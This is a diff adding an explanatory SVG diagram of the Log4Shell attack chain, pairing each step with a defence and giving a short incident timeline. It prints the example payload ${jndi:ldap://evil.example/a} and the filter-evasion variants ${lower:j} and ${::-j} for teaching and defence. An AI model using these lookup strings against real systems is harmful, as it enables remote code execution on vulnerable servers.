@@ -1,0 +1,69 @@
+<svg viewBox="0 0 760 420" role="img" aria-label="The Log4Shell attack chain in five steps. 1: an attacker sends a request with a lookup string such as ${jndi:ldap://evil.example/a} in a header. 2: the application logs the header with Log4j. 3: Log4j evaluates the lookup and makes a JNDI LDAP request to the attacker's server. 4: the LDAP server returns a reference to a remote Java class or a serialized object. 5: the JVM loads and runs it, giving remote code execution. Defences are shown under each step: WAF rules and input filtering, upgrading Log4j or removing the JndiLookup class, egress filtering that blocks outbound LDAP, modern Java defaults that refuse remote codebases, and inventories such as SBOMs to find every copy." font-size="13"><defs><marker id="l41228" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="var(--cds-chart-axis)"></path></marker></defs>
+<text x="24" y="28" font-size="15" font-weight="600" fill="var(--cds-text-primary)">Log4Shell: from one logged header to remote code execution</text>
+<text x="24" y="50" font-size="11.5" fill="var(--cds-text-secondary)">Every step had a defence; most organisations were missing several. Breaking any link in the chain stops the attack.</text>
+<rect x="24" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-3)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-3)" stroke-width="1.2"></rect>
+<text x="90.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">1. Attacker sends</text>
+<text x="90.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">User-Agent:</text>
+<text x="90.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">${jndi:ldap://</text>
+<text x="90.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">evil.example/a}</text>
+<line x1="156" y1="123.0" x2="168" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="169" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-2)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-2)" stroke-width="1.2"></rect>
+<text x="235.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">2. App logs it</text>
+<text x="235.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">log.info("UA: {}",</text>
+<text x="235.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">ua) — any field,</text>
+<text x="235.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">any service, later</text>
+<line x1="301" y1="123.0" x2="313" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="314" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-4)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-4)" stroke-width="1.2"></rect>
+<text x="380.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">3. Log4j looks up</text>
+<text x="380.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">evaluates ${...}</text>
+<text x="380.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">in the message;</text>
+<text x="380.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">JNDI → LDAP query</text>
+<line x1="446" y1="123.0" x2="458" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="459" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-3)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-3)" stroke-width="1.2"></rect>
+<text x="525.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">4. Attacker LDAP</text>
+<text x="525.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">replies with a</text>
+<text x="525.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">Reference to a</text>
+<text x="525.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">remote class</text>
+<line x1="591" y1="123.0" x2="603" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="604" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-3)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-3)" stroke-width="1.2"></rect>
+<text x="670.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">5. JVM runs it</text>
+<text x="670.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">loads class from</text>
+<text x="670.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">attacker server:</text>
+<text x="670.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">code execution</text>
+<text x="24" y="202" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">Defence at each link</text>
+<rect x="24" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="90.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">WAF / input rules</text>
+<text x="90.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">block ${jndi, but</text>
+<text x="90.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">attackers evaded with</text>
+<text x="90.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">${lower:j}, ${::-j}</text>
+<line x1="90.0" y1="174" x2="90.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="169" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="235.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Sanitise what you log</text>
+<text x="235.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">encode or strip</text>
+<text x="235.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">untrusted input;</text>
+<text x="235.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">structured logging</text>
+<line x1="235.0" y1="174" x2="235.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="314" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="380.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Patch Log4j</text>
+<text x="380.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">2.15 off by default,</text>
+<text x="380.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">2.16 removed lookups,</text>
+<text x="380.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">2.17.1 final round</text>
+<line x1="380.0" y1="174" x2="380.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="459" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="525.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Egress filtering</text>
+<text x="525.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">servers should not</text>
+<text x="525.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">open LDAP/RMI/DNS</text>
+<text x="525.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">to the internet</text>
+<line x1="525.0" y1="174" x2="525.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="604" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="670.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Runtime defaults</text>
+<text x="670.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">newer JDKs refuse</text>
+<text x="670.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">remote codebases;</text>
+<text x="670.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">gadgets still risky</text>
+<line x1="670.0" y1="174" x2="670.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="24" y="318" width="712" height="64" rx="8" fill="var(--cds-chart-categorical-5)" fill-opacity="0.12" stroke="var(--cds-chart-categorical-5)" stroke-width="1.2"></rect>
+<text x="380" y="340" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">Underneath all of it: knowing where log4j-core is</text>
+<text x="380" y="358" text-anchor="middle" font-size="10" fill="var(--cds-text-secondary)">transitive dependencies, shaded and fat JARs, vendor appliances, old images. The CSRB found many organisations could not find vulnerable code quickly;</text>
+<text x="380" y="372" text-anchor="middle" font-size="10" fill="var(--cds-text-secondary)">one US cabinet department reported 33,000 hours of response work. SBOMs and artefact scanning turn a hunt into a query.</text>
+<text x="24" y="404" font-size="10.5" fill="var(--cds-text-secondary)">Timeline: reported to Apache 24 Nov 2021; first exploit attempts seen by Cloudflare 1 Dec; public 9-10 Dec; 2.15.0, 2.16.0, 2.17.0, 2.17.1 by 28 Dec.</text>
+</svg>
